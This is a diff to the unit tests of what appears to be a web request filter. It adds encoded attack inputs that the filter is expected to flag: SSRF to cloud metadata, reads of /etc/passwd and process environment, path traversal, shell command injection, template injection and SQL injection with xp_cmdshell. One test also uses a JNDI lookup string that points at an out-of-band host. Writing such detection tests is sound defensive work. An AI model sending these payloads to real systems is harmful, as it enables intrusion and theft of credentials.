@@ -166,6 +166,17 @@ class Behaviour(unittest.TestCase):
             self.assertEqual(d.action, "throttle", q)
             self.assertEqual(s.check("203.0.113.12", "GET", "/search", q, BROWSER).action, "block", q)
 
+    def test_payloads_in_other_spellings(self):
+        cases = ["u=http%3A%2F%2F2852039166%2Flatest%2F", "u=http%3A%2F%2F%5B%3A%3Affff%3Aa9fe%3Aa9fe%5D%2F",
+                 "u=169.254.169.254%2Flatest%2Fmeta-data", "file=%2Fetc%2Fpasswd", "file=file%3A%2F%2F%2Fetc%2Fpasswd",
+                 "f=c%3A%5Cwindows%5Cwin.ini", "f=%2Fproc%2Fself%2Fenviron", "f=..%c0%af..%c0%af..%c0%afetc%c0%afpasswd",
+                 "h=127.0.0.1%3Bcat%24%7BIFS%7D%2Fetc%2Fhosts", "n=%7B%7B%27%27.__class__.__mro__%7D%7D",
+                 "id=1%27or%271%27like%271", "q=1%3B%20exec%20master..xp_cmdshell%20%27dir%27"]
+        for q in cases:
+            s, _ = shield()
+            d = s.check("203.0.113.12", "GET", "/item", q, BROWSER)
+            self.assertTrue(any(h.startswith("payload:") for h in d.hits), q)
+
     def test_oob_marker_in_header(self):
         s, _ = shield()
         h = dict(BROWSER, Referer="${jndi:ldap://c9abc.oast.fun/a}")
@@ -2118,6 +2129,9 @@ class Evasions(unittest.TestCase):
 # attack payload: a book with a colon or a year in brackets, quoted titles
 # joined by "and", recipes with apostrophes, programming questions.
 EVERYDAY_SEARCHES = [
+    # A developer forum's questions, which quote what attacks contain.
+    "169.254.169.254 metadata timeout", "permission denied /etc/passwd", "enable xp_cmdshell sql server 2019",
+    "where is win.ini on windows 11", "what is /proc/self/environ", "what is $IFS in bash", "jinja {{ user.name }} loop",
     # books
     "javascript: the good parts", "JavaScript: The Definitive Guide (7th edition)",
     "javascript: understanding the weird parts (course)", "Why We Sleep (2017) Matthew Walker",
@@ -2434,7 +2448,7 @@ class Cost(unittest.TestCase):
                  "' ", "' or ", "sleep ( ", "; ", "| cat ", "{{1 ", "${ ", "<%= 1", "on", "onload ", "<svg",
                  "backup.", "/wp-config.php.a", "/swagger/", "/admin/", "x.oast", "-.", "curl/",
                  ".pkl", "/__pycache__/a.pyc", "backup/", "/static/models/", "0123456789abcdef", "a" * 43 + "-",
-                 "AWS ", "AWS a", "AWS4-HMAC-SHA256", ".s3", "s3.", "s3"]
+                 "AWS ", "AWS a", "AWS4-HMAC-SHA256", ".s3", "s3.", "s3", ".", "..", "..\ufffd", "//", "file:/"]
         slow = []
         for name, rx in patterns:
             for atom in atoms:
